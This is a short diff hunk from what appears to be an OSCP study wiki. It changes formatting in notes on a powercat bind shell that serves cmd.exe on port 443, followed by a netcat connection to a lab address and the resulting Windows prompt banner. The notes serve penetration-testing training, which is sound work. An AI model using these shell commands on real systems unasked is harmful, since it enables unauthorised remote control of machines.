@@ -159,7 +159,7 @@ Welcome to the oscp wiki!
 
 - A powercat bind shell
 
-`powercat -l -p 443 -e cmd.exe`\
+`powercat -l -p 443 -e cmd.exe`
 
 `nc 10.11.0.22 443 `\
 `Microsoft Windows [Version 10.0.17134.590] (c) 2018 Microsoft Corporation. All rights reserved. `\
